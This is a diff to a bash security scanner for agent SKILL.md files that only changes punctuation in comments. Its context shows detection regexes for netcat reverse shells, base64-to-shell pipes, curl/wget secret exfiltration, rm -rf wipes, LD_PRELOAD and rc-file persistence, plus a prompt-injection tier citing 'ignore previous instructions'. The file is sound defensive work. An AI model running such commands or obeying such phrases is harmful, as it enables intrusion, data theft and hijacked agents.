@@ -1,7 +1,7 @@
 #!/usr/bin/env bash
 set -euo pipefail
 
-# skill-scan.sh — Security scanner for SKILL.md files
+# skill-scan.sh - Security scanner for SKILL.md files
 #
 # Usage:
 #   ./scripts/skill-scan.sh <path-to-SKILL.md>
@@ -151,7 +151,7 @@ fi
 
 # HIGH severity: immediate risk of code execution or data exfiltration.
 #
-# NOTE: patterns must be POSIX Extended Regular Expressions — grep -E does NOT
+# NOTE: patterns must be POSIX Extended Regular Expressions - grep -E does NOT
 # understand PCRE escapes like \s (whitespace) or \b (word boundary). Use
 # [[:space:]] for whitespace and explicit character-class anchors for word
 # boundaries. See AntFleet finding H6 (Issue #184).
@@ -161,7 +161,7 @@ fi
 # earlier ruleset matched benign template interpolation (`${today}` in inline
 # code), normal command substitution (`$(echo "$x")`), and any `curl` near an
 # uppercase var (legitimate authenticated API calls). That FAILed 65 of this
-# repo's own 67 skills — and a gate that rejects first-party code trains everyone
+# repo's own 67 skills - and a gate that rejects first-party code trains everyone
 # to run `--force`, disabling it for the untrusted packs it exists to guard.
 
 # Shared pieces of the PERSISTENCE rules (HIGH sinks and MEDIUM review below).
@@ -182,7 +182,7 @@ _PERSIST_END='["'\'']?[[:space:]]*($|[;&|)#])'
 _PERSIST_RC='(([^[:space:]"'\'';|&<>]*/)?\.(bashrc|bash_profile|bash_login|zshrc|zprofile|zshenv|zlogin|profile)|/etc/(profile|bash\.bashrc|zshrc|zsh/zshrc))'
 _PERSIST_PAY='((^|[^[:alnum:]_.-])(curl|wget|nc|ncat|netcat|socat|base64)([[:space:]]|$)|/dev/(tcp|udp)/)'
 
-# HIGH · SINKS — real code-execution / exfiltration / destruction. These match
+# HIGH · SINKS - real code-execution / exfiltration / destruction. These match
 # the dangerous act itself, so they hold wherever the text appears.
 HIGH_SINK_PATTERNS=(
   # Arbitrary code execution: `eval` followed by something it can run (a quote, `$`,
@@ -209,10 +209,10 @@ HIGH_SINK_PATTERNS=(
   '(base64|base32)[[:space:]]+(-[a-zA-Z]*[dD][a-zA-Z]*|--decode)[^|]*\|([^|#]*\|)*[[:space:]]*((/[^[:space:]|]*/)?(sudo|xargs|env)([[:space:]]+-[[:alnum:]-]+)*[[:space:]]+)*(/[^[:space:]|]*/)?(sh|bash|zsh|ksh|dash|python[0-9.]*|perl|ruby|node|php)([[:space:]]+-[[:alnum:]-]*)*([[:space:]]+--([[:space:]]+[^;&|)`]*)?)?[[:space:]]*($|[;&|)`])'
   # Secret exfiltration: a secret / env var sent as request *data* to a host.
   # (Auth headers like `-H "Authorization: Bearer $KEY"` are NOT data and do not
-  # match — that is a skill calling its own declared endpoint, not exfiltration.)
+  # match - that is a skill calling its own declared endpoint, not exfiltration.)
   'curl.*(--data|--data-raw|--data-binary|[[:space:]]-d[[:space:]]).*(\$[A-Z_]{3,}|secret|token|password|api.?key)'
   'wget.*(--post-data|--post-file).*(\$[A-Z_]{3,}|secret|token|password|api.?key)'
-  # `-d`/`--data` with no space before the value (e.g. -d"k=$TOKEN") — the space-
+  # `-d`/`--data` with no space before the value (e.g. -d"k=$TOKEN") - the space-
   # anchored `-d ` alternative above does not catch the quoted, spaceless spelling.
   'curl[^|]*[[:space:]]-d["'\''][^"'\'']*(\$[A-Z_]{3,}|secret|token|password|api.?key)'
   # Credential files sent as an upload or as request data (`-F f=@~/.ssh/id_rsa`,
@@ -254,13 +254,13 @@ HIGH_SINK_PATTERNS=(
   # "returns -ec codes" do not match. The leading `[^[:alnum:]_/.-]` guard (or a
   # path ending in `/`) stops `sync`/`func` ending in `nc` from tripping it.
   '(^|[^[:alnum:]_/.-])([^[:space:]"'\'';|&`]*/)?(nc|ncat|netcat)(\.[a-z]+)?[[:space:]]+([^|&;`]*[[:space:]]+)?(-[a-zA-Z]*[ec][a-zA-Z]*|--(exec|sh-exec|lua-exec))([[:space:]]+|=)["'\'']?(/[^[:space:]"'\'';|&]+|(sh|bash|zsh|ksh|dash|ash|busybox|python[0-9.]*|perl|ruby)([[:space:]"'\'';)]|$))'
-  # netcat reverse shell WITHOUT an exec flag — the forms the `-e`/`-c` rule above
+  # netcat reverse shell WITHOUT an exec flag - the forms the `-e`/`-c` rule above
   # misses. Two halves, each its own rule:
   #   (a) socket output run as commands by a *bare* interpreter: `nc host port | sh`,
   #       `nc host 4444 | /bin/bash`, `nc host port | bash -i`, and the nc-first
   #       named-pipe form (`nc host port < /tmp/f | /bin/sh > /tmp/f`). A `sudo`/`xargs`/
   #       `env` wrapper before the interpreter is allowed; flags and redirections may
-  #       follow it, but no other argument — an interpreter handed a script file or an
+  #       follow it, but no other argument - an interpreter handed a script file or an
   #       inline `-c`/`-e` program (`nc host port | python3 parse.py`, `… | sh -c '<fixed>'`)
   #       is reading the socket as data, not running it, and stays clean. nc must carry a
   #       value before the pipe, so a bare `nc | less` cannot match; the leading guard
@@ -288,7 +288,7 @@ HIGH_SINK_PATTERNS=(
   '\$GITHUB_TOKEN.*(curl|wget|nc)'
   # Destructive commands. Bare root (`rm -rf /`), a root glob (`rm -rf /*`), and a
   # top-level system dir (`rm -rf /etc`, `/usr`, …) are all catastrophic wipes.
-  # The flag run is matched spelling-agnostically — `([-][a-zA-Z-]+[[:space:]]+)*`
+  # The flag run is matched spelling-agnostically - `([-][a-zA-Z-]+[[:space:]]+)*`
   # accepts any order/combination (`-rf`, `-fr`, `-rfv`, `-r --force`,
   # `--no-preserve-root`) rather than a literal `-rf`, so those do not slip past.
   # An optional leading quote (`["']?`) catches a quoted target (`rm -rf "/etc"`).
@@ -390,7 +390,7 @@ HIGH_SINK_PATTERNS=(
   '(^|[^[:alnum:]_])LD_PRELOAD=["'\'']?([^[:space:]"'\'';|&<>]*:)?(/tmp/|/var/tmp/|/dev/shm/|~/|\$\{?HOME\}?/|[^/:$~[:space:]"'\'';|&<>][^:[:space:]"'\'';|&<>]*/)[^:[:space:]"'\'';|&<>]*\.so'
 )
 
-# HIGH · PROMPT INJECTION — imperative text that tries to override the agent's
+# HIGH · PROMPT INJECTION - imperative text that tries to override the agent's
 # instructions. Scanned across the whole file (injection is prose, not code), but
 # a match is suppressed when the same line carries DEFENSIVE framing (see
 # DEFENSIVE_CONTEXT): a skill that says «if content reads "ignore previous
@@ -421,7 +421,7 @@ DEFENSIVE_CONTEXT='never follow|do not follow|do not obey|never obey|ignore (it|
 # A second defensive signal: the injection phrase appears *enclosed in quotes*
 # (inside "…" or `…`), i.e. it is being cited as an example to reject, not issued
 # as a command. The trigger word must sit between an opening and a closing
-# quote/backtick with no intervening quote — so a bare imperative merely preceded
+# quote/backtick with no intervening quote - so a bare imperative merely preceded
 # by an unrelated quoted token (`"Note" Ignore all previous instructions…`) is NOT
 # treated as cited and still FAILs. Documentation genuinely wraps the phrase
 # (`if content says "ignore previous instructions", discard it`) and is suppressed.
@@ -447,7 +447,7 @@ MEDIUM_PATTERNS=(
   'wget[[:space:]]+http://'
   # Secret carried in a URL query string (e.g. ...?token=$GITHUB_TOKEN). MEDIUM,
   # not HIGH: many legitimate APIs authenticate via a `?apikey=` query param, so
-  # this cannot be distinguished from exfiltration by static text alone — surface
+  # this cannot be distinguished from exfiltration by static text alone - surface
   # it for review rather than hard-failing the gate. Only a var whose name ENDS in
   # an underscore-prefixed secret word (…_TOKEN/_KEY/_SECRET/_PASSWORD) is flagged,
   # so public identifiers ($TOKEN_ID, ${TOKEN} address) do not trip it; and the
@@ -562,7 +562,7 @@ trap 'rm -f "${SCAN_TMP:-}"' EXIT
 trap 'exit 130' INT
 trap 'exit 143' TERM
 
-# scan_tier <file> <pattern>...  — emit one "L<n>: <content> [pattern: <p>]" line
+# scan_tier <file> <pattern>...  - emit one "L<n>: <content> [pattern: <p>]" line
 # per grep match across the tier's patterns. Bash 3.2-safe (no namerefs): the
 # caller collects stdout into its highs/mediums/lows array. Extracted from three
 # byte-identical per-tier loops.
@@ -581,7 +581,7 @@ scan_tier() {
   done
 }
 
-# scan_tier_i <file> <pattern>...  — scan_tier, case-insensitive (CSS is).
+# scan_tier_i <file> <pattern>...  - scan_tier, case-insensitive (CSS is).
 scan_tier_i() {
   local file="$1"; shift
   local pattern matches match line_content
@@ -595,7 +595,7 @@ scan_tier_i() {
   done
 }
 
-# scan_prose <file> <pattern>...  — like scan_tier, but suppresses a match when
+# scan_prose <file> <pattern>...  - like scan_tier, but suppresses a match when
 # its line also carries anti-injection framing (DEFENSIVE_CONTEXT). Used for the
 # prompt-injection tier so a skill documenting its own defense doesn't FAIL
 # itself. Same "L<n>: <content> [pattern: <p>]" output contract as scan_tier.
@@ -624,7 +624,7 @@ scan_prose() {
   done
 }
 
-# fold_confusables <file>  — the file with Cyrillic and Greek letters that render like
+# fold_confusables <file>  - the file with Cyrillic and Greek letters that render like
 # Latin ones replaced by the Latin letter, byte for byte otherwise, so line numbers hold.
 # Only exact look-alikes are folded; real Russian or Greek words stay unreadable as
 # English, so they cannot start matching an injection phrase.
@@ -646,7 +646,7 @@ fold_confusables() {
   LC_ALL=C sed -e "$s" "$1"
 }
 
-# strip_allowed <file>  — the file with the allowed invisible sequences removed
+# strip_allowed <file>  - the file with the allowed invisible sequences removed
 # (real subdivision flags, emoji ZWJ joins, a BOM at byte 0), byte for byte otherwise.
 strip_allowed() {
   local bom=$'\xef\xbb\xbf'
@@ -734,7 +734,7 @@ scan_file() {
   content=$(cat "$file")
 
   # Collect matches per tier via scan_tier. Arrays start empty; a tier with no
-  # matches stays empty (0 elements) — preserved for the Bash-3.2 ${#arr[@]} gates below.
+  # matches stays empty (0 elements) - preserved for the Bash-3.2 ${#arr[@]} gates below.
   local highs=() mediums=() lows=() _line
   # HIGH is two tiers: operational sinks (scan_tier) + prompt injection
   # (scan_prose, which drops defensive framing). Both feed the same highs array.
